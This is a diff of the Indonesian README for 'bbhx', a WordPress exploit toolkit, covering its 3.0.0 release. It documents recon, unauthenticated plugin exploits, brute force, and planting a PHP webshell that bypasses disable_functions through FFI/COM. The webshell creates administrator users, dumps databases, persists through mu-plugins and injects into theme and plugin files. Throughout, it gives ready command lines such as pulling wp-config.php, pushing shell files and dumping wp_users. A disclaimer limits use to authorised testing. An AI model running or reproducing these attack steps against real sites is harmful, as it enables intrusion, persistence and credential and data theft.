@@ -1,11 +1,11 @@
 # bbhx — WordPress Exploit Toolkit
 
-**Versi:** `2.9.0`
+**Versi:** `3.0.0`
 **Bahasa:** PHP 8.1+ (CLI, multi-file: `bbhx.php` + `lib/*.php`)
 **Dites di:** Windows + PHP 8.2.12, WordPress 7.0.1 (wp2shell, MySQL/MariaDB) & WordPress 7.2 (lab plugin, SQLite)
 **Metode:** recon → cari vuln → unauth / brute / login → **dapetin webshell PHP** → eksekusi command / panel web
 
-`bbhx` itu tool CLI buat ngetes keamanan WordPress: recon → cari vuln → dapetin akses (lewat plugin rentan tanpa kredensial, brute force, atau kredensial valid) → pasang webshell PHP (`?bbhx=<command>`; sejak **v2.9.0** shell-nya = **bbhx shell v2**: exec engine + file manager + DB + PHP eval + panel web `?bbhx=panel`) → eksekusi command di server. Sejak **v2.5.0** kodenya di-split: `bbhx.php` cuma entry point (args + dispatch), logic-nya pecah jadi module-module di folder `lib/` biar gak pusing baca satu file raksasa.
+`bbhx` itu tool CLI buat ngetes keamanan WordPress: recon → cari vuln → dapetin akses (lewat plugin rentan tanpa kredensial, brute force, atau kredensial valid) → pasang webshell PHP (`?bbhx=<command>`; sejak **v3.0.0** shell-nya = **bbhx shell v3**: exec engine + bypass `disable_functions` (FFI/COM) + file manager + DB/dump + PHP eval + aksi WP (`wpadmin`/`wpplugins`/`wpcli`) + panel web ber-kunci `?bbhx=panel&k=<key>`, plus action `upgrade` buat naikin shell lama ke v3) → eksekusi command di server. Sejak **v2.5.0** kodenya di-split: `bbhx.php` cuma entry point (args + dispatch), logic-nya pecah jadi module-module di folder `lib/` biar gak pusing baca satu file raksasa.
 
 > ⚠️ **Disclaimer legal**
 > Tool ini cuma buat **edukasi** dan **pengujian ke sistem yang lo punya sendiri atau yang lo punya izin tertulis buat dites** (lab lokal, CTF, bug bounty dengan scope jelas, atau engagement pentest resmi).
@@ -23,7 +23,27 @@ Yang diambil dari pendekatan `php2shell` cuma **metodenya** — pola umum recon 
 
 ## Versi
 
-### v2.9.0 (rilis terakhir) — webshell v2: panel web + exec engine + file manager/DB/PHP + CLI shell
+### v3.0.0 (rilis terakhir) — webshell v3: panel ber-kunci, bypass disable_functions (FFI/COM), aksi WP (wpadmin/wpplugins/wpcli/dump) + upgrade shell lama
+
+- **Payload webshell naik ke bbhx shell v3** (`lib/shell.php:shell_code($key = null)`, single-file ~45 KB, PHP 7.2+, tetap kompatibel `?bbhx=<command>`):
+  - **Kunci panel** (`BBHX_KEY`): `panel` sekarang wajib `&k=<key>` (`hash_equals`; kosong/salah → `403 Forbidden`). Kunci random `k<16hex>` di-generate per proses (`shell_key()`), ditanam di payload saat install/upgrade (plugin zip, editor snippet, polyglot, `upgrade`), dan disimpan di state `shell.key` + `shell.sv = 3` (`shell_stamp()`). `?bbhx=<cmd>` mentah dan aksi lain tetap **tanpa kunci** (kompatibel; level keamanannya sama dengan raw command). Kunci cuma penghalang panel di browser — bukan autentikasi kuat (kunci ada di isi file payload).
+  - **Bypass `disable_functions`**: exec engine nambah fallback **FFI** (`_popen` msvcrt / `popen` libc via `FFI::cdef`, kalau ekstensi FFI aktif dan `ffi.enable` bukan false/0/off) lalu **COM** (`WScript.Shell`, `com_dotnet`, Windows). `info` nambah `shell_version: 3`, `key_required`, `exec_engine` (engine pertama yang kepakai), `ext.ffi`, `ext.com`, `ext.wp_cli_phar`. Urutan: `shell_exec → exec → system → passthru → popen → proc_open → ffi → com`; kalau semua mati → pesan jujur `[bbhx] semua exec function disabled (...)`.
+  - **Aksi WP baru** (butuh `wp-load.php`; kalau WordPress gagal di-load → error JSON jujur):
+    - `wpadmin&u=&p=[&e=&role=]` → bikin user via `wp_insert_user` (default role administrator, email default `<login>@<host>.local` — host tanpa port); JSON `{ok, id, user_login, user_email, roles}`.
+    - `wpplugins` → `get_plugins()` + `active_plugins`; JSON `{ok, count, items:[{file, name, version, active}]}`.
+    - `wpcli&c=<args>` → jalanin `wp` (PATH) / `php wp-cli.phar` (docroot / naik 5 level / temp) `--path=<ABSPATH> <args>`; JSON `{ok, cmd, output}`; kalau wp-cli gak ketemu → error jujur.
+    - `dump[&t=tabel1,tabel2]` → dump SQL (`CREATE TABLE` + `INSERT`, `SHOW TABLES`, `MYSQLI_USE_RESULT`, flush tiap 500 row); error DB → JSON 500.
+  - **Panel**: JS pakai `U(q)` (`?bbhx=<q>&k=<K>`), `var K='<key>'`; semua fetch (cmd/ls/read/write/upload/rm/mkdir/sql/php/info/persist/selfdestruct) ikut bawa `k`. Tanpa `k` → 403.
+- **CLI baru** (`bbhx.php`, `lib/commands.php`):
+  - `upgrade` → upgrade shell lama (v2; atau v3 kalau `--force`) di target jadi v3: baca `?bbhx=info` → tulis payload v3 (kunci baru) ke file shell sendiri via `?bbhx=write` (base64 form POST) → verifikasi `shell_version=3` + `verify_shell` → state diperbarui (`key` + `sv=3`). Kalau in-place gagal (mis. opcache/izin), fallback tulis file baru `bbhx-<8hex>.php` di folder yang sama → verify → state pindah ke URL baru → shell lama dihapus via `rm`. Shell v1 (tanpa `info`) gagal jujur → pasang ulang.
+  - `wpadmin [--wp-user U] [--wp-pass P] [--wp-email E] [--wp-role R]` (default: login `bbhx_<6hex>` + password acak 16 hex + role administrator) → cetak kredensial.
+  - `wpplugins`, `wpcli --cmd "plugin list"`, `dump [--tables a,b] [--out FILE]` (default `bbhx_dump_<host>.sql`).
+  - `panel`: lookup kunci dari `--key` / state (kalau URL cocok) → URL panel + `&k=`; 403 → pesan jelas (butuh `--key`). `cmd`/`info`/`shell`/`exploit` nampilin `shell v3 (engine)`; `shell`/`exploit`/`panel` nampilin URL panel ber-kunci.
+  - Opsi baru: `--key`, `--force`, `--tables`, `--wp-user`, `--wp-pass`, `--wp-email`, `--wp-role`.
+- **Selftest** 41 cek hijau: tambah cek `shell_code` v3 (kunci di payload, `shell_version => 3`, FFI/COM, aksi dump/wpadmin/wpplugins/wpcli, `U(q)` + `K`), `shell_stamp`, `shell_url_action` dengan `k`, runtime (`info` `shell_version=3` + `key_required=1`, panel tanpa k → 403, panel dengan k → HTML, raw cmd tanpa k tetap jalan).
+- **Tes lab** (WordPress 7.0.1 + MariaDB, Apache 8081; shell v2 plugin `bbhxshell` di state lama): `upgrade` in-place v2 → v3 OK (`shell v3 aktif (exec_engine=shell_exec)`), state dapat `key` + `sv=3`; panel tanpa k → 403, dengan k → HTML; `upgrade` lagi → "sudah v3"; `upgrade --force` → kunci baru, kunci lama → 403; `info` nampilin `shell: v3 | exec_engine=shell_exec | panel_key=ya`; `panel` OK; `wpplugins` (akismet, hello); `wpadmin` bikin `bbhx_t1` → login `wp-login.php` 302 → dashboard 200 → user dihapus via `sql`; `wpadmin` default email `<login>@127.0.0.1.local`; `wpcli --cmd "plugin list"` OK (wp-cli.phar di docroot); `dump` 174 KB / 12 tabel (CREATE+INSERT `wp_users`) + `dump --tables wp_options` 1 tabel; `ls`, `sql`, `cmd` tetap OK. Catatan: upgrade in-place nimpa file shell → kalau shell-nya file plugin, header plugin ikut hilang (gak terdaftar di `get_plugins`, shell tetap jalan lewat URL). **Belum dites**: `disable_functions` beneran di PHP Apache (baru harness CLI: popen dkk disabled → proc_open fallback; semua disabled → pesan jujur), FFI/COM beneran (di mesin tes ekstensi ffi/com gak ada), `wpadmin` di shell v2 (pesan upgrade), `dump` di DB besar.
+
+### v2.9.0 — webshell v2: panel web + exec engine + file manager/DB/PHP + CLI shell
 
 - **Payload webshell di-upgrade jadi bbhx shell v2** (`lib/shell.php:shell_code()`, single-file ~34 KB, PHP 7.2+, tetap kompatibel `?bbhx=<command>`):
   - **Exec engine**: fallback `shell_exec` → `exec` → `system` → `passthru` → `popen` → `proc_open` (hormat `disable_functions`); aksi `cmd&c=<cmd>[&cwd=<dir>]`; command mentah `?bbhx=<cmd>` juga dukung `&cwd=`.
@@ -283,14 +303,19 @@ php bbhx.php -u http://127.0.0.1:8080 cmd --cmd "whoami"
 | `brute` | Brute force login via `xmlrpc.php` multicall (fallback `wp-login.php`). Butuh `-U` / `-P` (kalau gak diisi: user `admin` + password umum bawaan). |
 | `shell` | Cari & pasang webshell: plugin unauth dulu, kalau gagal baru login + upload/editor. |
 | `cmd` | Jalanin command lewat webshell (dari cache state, `--shell-url`, atau cari shell baru otomatis); `--cwd DIR` buat working dir. |
-| `panel` | Cek shell v2 (`?bbhx=panel`) hidup lalu cetak URL panel web (terminal, files, database, PHP, info). |
-| `info` | Info server + `wp-config.php` lewat shell v2 (`?bbhx=info`): PHP/SAPI/OS, user, ekstensi, disable_functions, DB, WP version. |
-| `ls` | Listing folder remote (`--dir DIR`, default cwd shell) lewat shell v2. |
+| `panel` | Cek panel shell v3 (`?bbhx=panel&k=<key>`) hidup lalu cetak URL panel web ber-kunci (terminal, files, database, PHP, info); kunci diambil dari `--key` / state. |
+| `info` | Info server + `wp-config.php` lewat shell v3 (`?bbhx=info`): PHP/SAPI/OS, user, ekstensi, disable_functions, exec_engine, DB, WP version, versi shell. |
+| `ls` | Listing folder remote (`--dir DIR`, default cwd shell) lewat shell v2/v3. |
 | `pull` | Download file remote ke lokal: `--remote PATH [--out FILE]`. |
 | `push` | Upload file lokal ke remote (multipart): `--local FILE [--remote PATH]`. |
 | `sql` | Query DB target via `wp-config.php` (`--sql "SELECT ..."`); SELECT dicetak tabel, exec → affected/insert_id. |
+| `dump` | Dump database ke file SQL lokal lewat shell v3: `[--tables a,b] [--out FILE]` (default `bbhx_dump_<host>.sql`). |
+| `wpadmin` | Bikin user WordPress (default administrator) lewat shell v3: `[--wp-user U] [--wp-pass P] [--wp-email E] [--wp-role R]`; tanpa opsi = kredensial acak. |
+| `wpplugins` | Daftar plugin WP + versi + status aktif (`get_plugins()`) lewat shell v3. |
+| `wpcli` | Jalanin WP-CLI di target lewat shell v3: `--cmd "plugin list"`. |
+| `upgrade` | Upgrade shell lama di target (v2 → v3, atau `--force` tulis ulang v3) di tempat + kunci panel baru; fallback file baru kalau in-place gagal. |
 | `exploit` | `scan` + `shell` sekaligus. |
-| `selftest` | Tes internal tool (gak butuh `-u`): version compare, parser multicall, lint shell & snippet, builder shell v2, generator zip, sinkronisasi DB. |
+| `selftest` | Tes internal tool (gak butuh `-u`): version compare, parser multicall, lint shell & snippet, builder shell v3 (kunci + runtime 403/HTML), generator zip, sinkronisasi DB. |
 
 ---
 
@@ -308,7 +333,14 @@ php bbhx.php -u http://127.0.0.1:8080 cmd --cmd "whoami"
 | `--dir DIR` | Folder remote buat action `ls` (default: cwd shell). |
 | `--remote PATH` | Path file remote: sumber buat `pull`, tujuan buat `push`. |
 | `--local FILE` | File lokal buat action `push`. |
-| `--out FILE` | File lokal hasil `pull` (default: nama file remote). |
+| `--out FILE` | File lokal hasil `pull` (default: nama file remote) atau `dump` (default: `bbhx_dump_<host>.sql`). |
+| `--tables a,b` | Subset tabel buat action `dump` (default: semua tabel). |
+| `--key KEY` | Kunci panel shell v3 (`k`) kalau gak ada di state (mis. pakai `--shell-url` tanpa state). |
+| `--force` | Action `upgrade`: tulis ulang walau sudah v3 (kunci panel baru). |
+| `--wp-user LOGIN` | Action `wpadmin`: login user baru (default acak `bbhx_<6hex>`). |
+| `--wp-pass PASS` | Action `wpadmin`: password (default acak 16 hex). |
+| `--wp-email EMAIL` | Action `wpadmin`: email (default `<login>@<host>.local`). |
+| `--wp-role ROLE` | Action `wpadmin`: role (default `administrator`). |
 | `--shell-name N` | Nama file webshell (default `bbhx.php`). |
 | `--shell-url URL` | Paksa pakai shell tertentu (skip cache / pencarian). |
 | `--timeout N` | Timeout HTTP per request, detik (default 20). |
@@ -364,7 +396,7 @@ php bbhx.php -u http://target.local cmd --cmd "id; uname -a"
 # pakai shell yang udah ketemu manual
 php bbhx.php -u http://target.local cmd --shell-url "http://target.local/wp-content/uploads/simple-file-list/bbhxabc123.php" --cmd "ls -la"
 
-# shell v2: panel web + info + file manager + DB (butuh payload v2; pasang ulang shell kalau masih lama)
+# shell v3: panel ber-kunci + info + file manager + DB/dump + aksi WP (butuh payload v3; shell lama -> upgrade / pasang ulang)
 php bbhx.php -u http://target.local panel
 php bbhx.php -u http://target.local info
 php bbhx.php -u http://target.local ls --dir /var/www/html/wp-content
@@ -372,6 +404,13 @@ php bbhx.php -u http://target.local sql --sql "SELECT user_login,user_email FROM
 php bbhx.php -u http://target.local pull --remote /var/www/html/wp-config.php --out wp-config.php
 php bbhx.php -u http://target.local push --local shell.php --remote /var/www/html/wp-content/uploads/x.php
 php bbhx.php -u http://target.local cmd --cmd "id" --cwd /var/www/html
+php bbhx.php -u http://target.local dump --out db.sql
+php bbhx.php -u http://target.local dump --tables wp_users,wp_usermeta --out users.sql
+php bbhx.php -u http://target.local wpadmin --wp-user bbhx_admin --wp-pass 'S3cret!pass'
+php bbhx.php -u http://target.local wpplugins
+php bbhx.php -u http://target.local wpcli --cmd "plugin list"
+php bbhx.php -u http://target.local upgrade            # shell v2 di target -> v3 (kunci baru, state ikut diupdate)
+php bbhx.php -u http://target.local panel --key k1234abcd5678ef90   # kalau URL shell gak ada di state
 
 # ActivityPub (CVE-2026-131965): payload server otomatis (bbhx nyalain php -S di port 8080/80)
 php bbhx.php -u http://target.local shell
@@ -417,7 +456,7 @@ php bbhx.php selftest
       - **Theme editor** — `theme-editor.php`: inject snippet shell setelah `<?php`. **Tema non-aktif dicoba dulu** (lebih aman + gak kena loopback check WP).
       - **Plugin editor** — `plugin-editor.php`: sama, inject snippet ke file plugin utama. **Plugin non-aktif dulu** (urut dari halaman editor paling kecil; file > 700 KB di-skip), baru plugin aktif.
    5. Tiap kandidat diverifikasi: `GET <shell>?bbhx=echo+BBHX_OK`.
-5. **Eksekusi** — `cmd` manggil `<shell>?bbhx=<urlencoded command>` (+ `&cwd=` kalau `--cwd`), output dikembalikan apa adanya lalu di-`rtrim`. Shell v2 nambah aksi bawaan (`panel`, `info`, `ls`, `read`, `write`, `upload`, `download`, `rm`, `mkdir`, `rename`, `chmod`, `find`, `sql`, `php`, `persist`, `selfdestruct`, `cmd`) yang dipanggil CLI lewat `shell_url_action()`.
+5. **Eksekusi** — `cmd` manggil `<shell>?bbhx=<urlencoded command>` (+ `&cwd=` kalau `--cwd`), output dikembalikan apa adanya lalu di-`rtrim`. Shell v3 nambah aksi bawaan (`panel` ber-kunci `k`, `info`, `ls`, `read`, `write`, `upload`, `download`, `rm`, `mkdir`, `rename`, `chmod`, `find`, `sql`, `dump`, `wpadmin`, `wpplugins`, `wpcli`, `php`, `persist`, `selfdestruct`, `cmd`) yang dipanggil CLI lewat `shell_url_action()`; state nyimpen `shell.key` + `shell.sv` buat panel/upgrade.
 
 ---
 
@@ -613,14 +652,15 @@ Bukan lab — target beneran yang lo punya (nggak diubah apa-apa, cuma baca + su
 
 ---
 
-## Webshell yang dipakai (bbhx shell v2)
+## Webshell yang dipakai (bbhx shell v3)
 
-- **Handler lama tetap jalan:** `?bbhx=<command>` (GET atau POST) → plain text. Fallback eksekusi: `shell_exec` → `exec` → `system` → `passthru` → `popen` → `proc_open` (fungsi yang ada di `disable_functions` di-skip). Tambah `&cwd=<dir>` buat working dir.
-- **Aksi bawaan** (shell v2; param GET/POST — `bbhx=<aksi>&...`):
+- **Handler lama tetap jalan:** `?bbhx=<command>` (GET atau POST) → plain text, **tanpa kunci**. Fallback eksekusi: `shell_exec` → `exec` → `system` → `passthru` → `popen` → `proc_open` → **FFI** (`_popen` msvcrt di Windows / `popen` libc di Linux, kalau ekstensi `ffi` aktif & `ffi.enable` bukan false/0/off) → **COM** (`WScript.Shell`, Windows + `com_dotnet`) — fungsi yang ada di `disable_functions` di-skip. Tambah `&cwd=<dir>` buat working dir.
+- **Kunci panel (`k`)**: `panel` wajib `&k=<BBHX_KEY>` (`hash_equals`; kosong/salah → `403 Forbidden`). Kunci `k<16hex>` random dari `shell_key()` ditanam di payload (konstanta `BBHX_KEY`) waktu install/upgrade dan disimpan di state `shell.key`; payload tanpa kunci (`BBHX_KEY = ''`, mis. `shell_code('')`) = panel terbuka (perilaku lama). **Bukan auth kuat**: kunci ada di isi file payload; aksi lain (`?bbhx=ls&f=...`, `?bbhx=wpadmin`, raw cmd) tetap gak pakai kunci.
+- **Aksi bawaan** (shell v3; param GET/POST — `bbhx=<aksi>&...`; `panel` juga butuh `k`):
   | Aksi | Param | Hasil |
   |---|---|---|
-  | `panel` | – | HTML UI inline: Terminal, Files (browse/edit/upload/download/rm/mkdir), Database (query + tabel), PHP eval, Info + tombol Persist / Self-destruct |
-  | `info` | – | JSON `{ok, info:{php, sapi, os, uname, user, cwd, doc_root, server, self, self_url, disable_functions, open_basedir, memory_limit, max_execution_time, upload_max_filesize, post_max_size, free_space, total_space, ext:{...}, wp_config, db_name, db_user, db_pass, db_host, table_prefix, wp_version}}` |
+  | `panel` | `k` | HTML UI inline ber-kunci: Terminal, Files (browse/edit/upload/download/rm/mkdir), Database (query + tabel), PHP eval, Info + tombol Persist / Self-destruct; JS `U(q)` nempel `&k=` |
+  | `info` | – | JSON `{ok, info:{php, sapi, os, uname, user, cwd, doc_root, server, self, self_url, shell_version, key_required, exec_engine, disable_functions, open_basedir, memory_limit, max_execution_time, upload_max_filesize, post_max_size, free_space, total_space, ext:{mysqli, pdo_mysql, curl, openssl, gd, zip, posix, proc_open, ffi, com, wp_cli_phar, ...}, wp_config, db_name, db_user, db_pass, db_host, table_prefix, wp_version}}` |
   | `ls` | `d` | JSON listing (`items[]`: name, path, type, size, mtime, perm, writable; `parent`, `dir`) |
   | `find` | `d`, `q` | JSON cari file rekursif (wildcard `*`/`?` atau substring; maks 200, depth 8) |
   | `read` | `f`, `b64` | isi file mentah (maks 4 MB; `b64=1` → base64) |
@@ -632,28 +672,32 @@ Bukan lab — target beneran yang lo punya (nggak diubah apa-apa, cuma baca + su
   | `rename` | `f`, `t` | rename/move |
   | `chmod` | `f`, `m` | chmod (oktal, default 0644) |
   | `sql` | `q` | query via wp-config.php (mysqli): SELECT → `{columns, rows, count, truncated}` (maks 2000), exec → `{affected, insert_id}` |
+  | `dump` | `t` | dump SQL semua tabel / subset `t=a,b` (CREATE TABLE + INSERT; error → JSON 500) |
+  | `wpadmin` | `u`, `p`, `e`, `role` | bikin user via `wp_insert_user` → `{ok, id, user_login, user_email, roles}` |
+  | `wpplugins` | – | `{ok, count, items:[{file, name, version, active}]}` |
+  | `wpcli` | `c` | jalanin `wp`/`php wp-cli.phar --path=<ABSPATH> <args>` → `{ok, cmd, output}` |
   | `php` / `eval` | `c` | eval kode PHP (base64 atau mentah), output ditangkap, error → `[bbhx] eval error: ...` |
-  | `persist` | `f` | copy payload ini ke path `f` (default `wp-content/mu-plugins/bbhx-persist.php`) |
+  | `persist` | `f` | copy payload ini ke path `f` (default `wp-content/mu-plugins/bbhx-persist.php`) — versi + kunci ikut kebawa |
   | `selfdestruct` | `confirm=1` | hapus file shell ini (tanpa `confirm=1` → error JSON) |
   | `cmd` | `c`, `cwd` | jalankan command → plain text (dipakai panel terminal) |
-- **Tanpa auth**: semua aksi di atas (termasuk panel) gak pakai token/login — siapa pun yang bisa akses URL shell bisa pakai. `panel` cuma membungkus aksi-aksi yang sama.
-- **Plugin zip upload** (`bbhxshell/bbhxshell.php`): file PHP valid dengan header plugin `Plugin Name: BBHX Shell` / `Version: 2.0` + payload shell v2 (tanpa tag `<?php` kedua).
-- **Editor** (theme/plugin): snippet = `editor_inline_snippet()` (shell v2 tanpa `<?php`, diawali `if (isset($_GET['bbhx']) || isset($_POST['bbhx'])) { ... exit; }`), disisipkan `inject_snippet()` setelah `<?php` (setelah `declare(...)` kalau ada). Tetap jalan walau file aslinya punya guard `defined('ABSPATH') || exit;`; kalau file gak punya `<?php` sama sekali, snippet ditambahin sebagai blok `<?php ... ?>` di akhir.
+- **Upgrade**: `upgrade` nulis payload v3 (kunci baru) ke file shell sendiri lewat `write` → verify `shell_version=3`; fallback file `bbhx-<8hex>.php` di folder yang sama kalau in-place gagal. In-place nimpa file → kalau shell-nya file plugin, header plugin ikut hilang (gak muncul di `get_plugins`).
+- **Plugin zip upload** (`bbhxshell/bbhxshell.php`): file PHP valid dengan header plugin `Plugin Name: BBHX Shell` / `Version: 2.0` + payload shell v3 (tanpa tag `<?php` kedua; kunci dari `shell_key()`).
+- **Editor** (theme/plugin): snippet = `editor_inline_snippet()` (shell v3 tanpa `<?php`, diawali `if (isset($_GET['bbhx']) || isset($_POST['bbhx'])) { ... exit; }`), disisipkan `inject_snippet()` setelah `<?php` (setelah `declare(...)` kalau ada). Tetap jalan walau file aslinya punya guard `defined('ABSPATH') || exit;`; kalau file gak punya `<?php` sama sekali, snippet ditambahin sebagai blok `<?php ... ?>` di akhir.
 - **Polyglot** (ActivityPub, GravityForms, WP Rocket): `ap_tail_code()` = `shell_code() . "\n?>\n"` ditempel di ekor gambar/asset; prefix biner dibuang `ob_end_clean()` (best effort — kalau output buffering target mati, prefix bisa ikut ke output).
-- **Shell v1 (cache lama)**: `?bbhx=<command>` doang yang jalan; `info`/`panel`/`ls`/`sql`/`pull`/`push` gagal jujur + saran pasang ulang (`shell` / `exploit`).
+- **Shell lama (cache lama)**: shell v1 cuma `?bbhx=<command>`; shell v2 jalan untuk raw cmd + aksi v2 tapi `panel` tanpa kunci (v2 gak punya `BBHX_KEY`), `info` belum ada `shell_version`/`exec_engine`, aksi `dump`/`wpadmin`/`wpplugins`/`wpcli` gagal jujur → `upgrade` (v2) atau pasang ulang `shell`/`exploit` (v1).
 
 ---
 
 ## Output JSON (`--json`)
 
 - Stdout cuma JSON valid; pesan debug (`--debug`) ke stderr.
-- Key tergantung action, mis. `scan` → `tool`, `target`, `wp`, `plugins`, `themes`, `users`, `uploads`, `checks`, `vulns`, `wp_file_manager`; `shell` → `target`, `shell`, `pe_upload`, `activitypub` (kalau jalur ActivityPub kepakai: `payload`, `port`, `rung`, `shell`, `comments`, `cached`), `gravityforms` / `wprocket` / `wp2shell` (kalau modulnya kepakai — `gravityforms`: `form`, `mode`, `name`, `shell` / `landed`; `wprocket`: `beacon_url`, `css`, `font`, `server`, `shell`, `executed`; `wp2shell`: `endpoint`, `prefix`, `admin_id`, `oembed_ids`, `user`, `admin_url`); `cmd` → `cmd`; `panel` → `panel` (`url`, `ok`); `info` → `shell_info`; `ls` → `ls` (`dir`, `parent`, `items`); `pull` → `pull` (`remote`, `local`, `bytes`); `push` → `push` (`local`, `remote`, `bytes`); `sql` → `sql` (`query`, `result`); `shell` / `exploit` → `shell_info` juga kalau shell v2 (info singkat dari `?bbhx=info`).
+- Key tergantung action, mis. `scan` → `tool`, `target`, `wp`, `plugins`, `themes`, `users`, `uploads`, `checks`, `vulns`, `wp_file_manager`; `shell` → `target`, `shell`, `pe_upload`, `activitypub` (kalau jalur ActivityPub kepakai: `payload`, `port`, `rung`, `shell`, `comments`, `cached`), `gravityforms` / `wprocket` / `wp2shell` (kalau modulnya kepakai — `gravityforms`: `form`, `mode`, `name`, `shell` / `landed`; `wprocket`: `beacon_url`, `css`, `font`, `server`, `shell`, `executed`; `wp2shell`: `endpoint`, `prefix`, `admin_id`, `oembed_ids`, `user`, `admin_url`); `cmd` → `cmd`; `panel` → `panel` (`url`, `ok`); `info` → `shell_info`; `ls` → `ls` (`dir`, `parent`, `items`); `pull` → `pull` (`remote`, `local`, `bytes`); `push` → `push` (`local`, `remote`, `bytes`); `sql` → `sql` (`query`, `result`); `dump` → `dump` (`local`, `bytes`, `tables`); `wpadmin` → `wpadmin` (`id`, `user_login`, `user_pass`, `user_email`, `roles`, `url`); `wpplugins` → `wpplugins` (`count`, `items`); `wpcli` → `wpcli` (`args`, `cmd`, `output`); `upgrade` → `upgrade` (`url`, `from`, `to`, `changed`, `in_place` / `old_url`); `panel` juga `key_required`; `shell` / `exploit` → `shell_info` juga kalau shell v2/v3 (info singkat dari `?bbhx=info`; `shell` array dapat tambahan `key` + `sv`).
 - `pe_upload` cuma muncul kalau jalur Elementor Forms kepakai: `{ "ext": "php", "status": "shell" | "found-noexec", "url": "...", "probes": 8790, "secs": 7.9 }`.
 - Contoh:
 
 ```json
 {
-  "tool": { "name": "bbhx", "version": "2.9.0" },
+  "tool": { "name": "bbhx", "version": "3.0.0" },
   "target": "http://127.0.0.1:8080",
   "shell": {
     "url": "http://127.0.0.1:8080/wp-content/uploads/elementor/forms/6b35102e27264.php",
@@ -678,7 +722,7 @@ Disimpan di temp dir sistem (`sys_get_temp_dir()`, di Windows biasanya `%TEMP%`)
 
 | File | Isi |
 |---|---|
-| `bbhx_state_<md5(base_url)>.json` | Cache shell: `url`, `type`, `user`. |
+| `bbhx_state_<md5(base_url)>.json` | Cache shell: `url`, `type`, `user`, `key` (kunci panel shell v3), `sv` (versi shell, 3). |
 | `bbhx_<md5(base_url)>.jar` | Cookie jar curl. |
 | `bbhx_shell.php` | Payload webshell lokal yang diupload. |
 | `bbhx_plugin.zip` | Zip plugin `bbhxshell` (buat plugin zip upload). |
@@ -746,6 +790,9 @@ rm -f /tmp/bbhx_*
   - Di luar rentang versi (mis. 7.2, 6.9.5+, 7.0.2+) modul gak dipanggil; 6.8.0–6.8.5 cuma di-flag sebagai SQLi (belum ada jalur RCE tanpa batch desync).
   - Pretty permalink butuh rewrite `.htaccess`/nginx yang normal; kalau 404 → otomatis fallback ke `?rest_route=/batch/v1`.
 - **Shell bisa ketinggalan di server** kalau verifikasi gagal (mis. zip revslider udah ekstrak tapi koneksi putus) — selalu bersih-bersih manual setelah tes.
+- **Kunci panel shell v3 (`k`) bukan autentikasi kuat**: kuncinya cuma penghalang akses panel di browser (tanpa `k` → 403) dan tersimpan di isi file payload; raw command (`?bbhx=<cmd>`) dan aksi lain tetap terbuka tanpa kunci (setara dengan punya akses ke shell-nya). Pakai `selfdestruct&confirm=1` / hapus file kalau udah selesai.
+- **Bypass `disable_functions` (FFI/COM)**: FFI butuh ekstensi `ffi` aktif dan `ffi.enable` bukan `false`/`0`/`off`; COM cuma di Windows dengan `com_dotnet`. Kalau dua-duanya gak tersedia dan semua fungsi exec di-disable → pesan jujur `[bbhx] semua exec function disabled (...)`. Di mesin tes ekstensi `ffi`/`com` gak ada → jalur ini baru dites lewat review + fallback `proc_open`.
+- **`upgrade` in-place** nimpa file shell sendiri: kalau shell-nya file plugin (`bbhxshell.php`), header `Plugin Name` ikut hilang → plugin gak lagi terdaftar di `get_plugins`/wp-admin, tapi shell tetap jalan lewat URL. `upgrade --force` bikin kunci panel baru (kunci lama langsung 403).
 - **`brute` tanpa `-P`** pakai daftar password umum bawaan; tanpa `-U` pakai user `admin`.
 - **JSON mode**: kalau `shell` / `exploit` gagal total, tool langsung exit 1 tanpa output JSON (record `shell: null` gak sempat dicetak). Kalau sukses, stdout cuma JSON valid.
 
@@ -754,8 +801,9 @@ rm -f /tmp/bbhx_*
 ## Bersih-bersih setelah pentest
 
 - Uninstall plugin `bbhxshell` (atau hapus folder `wp-content/plugins/bbhxshell/`).
-- Shell v2: kalau sempat `persist` → hapus `wp-content/mu-plugins/bbhx-persist.php` (atau path custom yang dipakai); kalau sempat `selfdestruct&confirm=1` file shell aslinya udah kehapus.
-- Kalau sempat lewat editor: balikin file yang diedit (hapus blok `if (isset($_GET['bbhx']) || isset($_POST['bbhx'])) { ... }` di awal file setelah `<?php` — sistematisnya: cari `BBHX_SELF` / `bbhx_s_exec`).
+- Shell v3: kalau sempat `persist` → hapus `wp-content/mu-plugins/bbhx-persist.php` (atau path custom yang dipakai; payload persist = salinan shell v3, kunci ikut); kalau sempat `selfdestruct&confirm=1` file shell aslinya udah kehapus; kalau `upgrade` fallback bikin file `bbhx-<8hex>.php` di folder shell lama — cek folder itu.
+- Kalau sempat `wpadmin` → hapus user `bbhx_<6hex>` (atau `--wp-user`) lewat wp-admin → Users / `wp user delete <login> --reassign=1`; kalau `dump` → hapus file `.sql` lokal.
+- Kalau sempat lewat editor: balikin file yang diedit (hapus blok `if (isset($_GET['bbhx']) || isset($_POST['bbhx'])) { ... }` di awal file setelah `<?php` — sistematisnya: cari `BBHX_SELF` / `bbhx_s_exec` / `BBHX_KEY`).
 - Hapus file shell di:
   - `wp-content/uploads/` (kalau lewat REST/async upload)
   - `wp-content/plugins/wp-file-manager/lib/files/bbhx.php` (plus subfolder `bbhx` kalau kebikin)
@@ -790,7 +838,7 @@ DB bawaan ada di fungsi `vuln_db()` dalam `lib/recon.php` — formatnya array:
 
 Entri cocok kalau versi terdeteksi `<= max` (`version_compare`); opsional `min` (cocok kalau `ver >= min`). Daftar plugin yang di-probe (selain yang kelihatan di HTML) ada di `probe_plugin_slugs()`; file penanda plugin ada di `probe_plugin_statics()` (statis: readme / changelog / license / release_log) dan `probe_plugin_files()` (file utama `.php`, cuma dihitung kalau code 200).
 
-Isi bawaan **v2.9.0**:
+Isi bawaan **v3.0.0**:
 
 | Target | Versi rentan | CVE | Keterangan |
 |---|---|---|---|
@@ -820,10 +868,10 @@ Sejak **v2.5.0** koden di-split (sebelumnya monolith `bbhx.php` ~2567 baris):
 
 ```
 bbhx/
-├─ bbhx.php            # entry: globals + require lib/*.php + parse args + dispatch (~166 baris)
+├─ bbhx.php            # entry: globals + require lib/*.php + parse args + dispatch (~180 baris)
 ├─ lib/
 │  ├─ core.php         # helper, output berwarna, class Http, state/verify, page helper
-│  ├─ shell.php        # payload bbhx shell v2 (exec, file manager, DB, PHP eval, panel) + shell_url_action + builder zip + editor snippet
+│  ├─ shell.php        # payload bbhx shell v3 (exec+ffi/com, file manager, DB/dump, PHP eval, wpadmin/wpplugins/wpcli, panel ber-kunci) + shell_key/shell_stamp + shell_url_action + builder zip + editor snippet
 │  ├─ recon.php        # recon WP + vuln_db + vuln_hits + probe plugin/theme/user/uploads
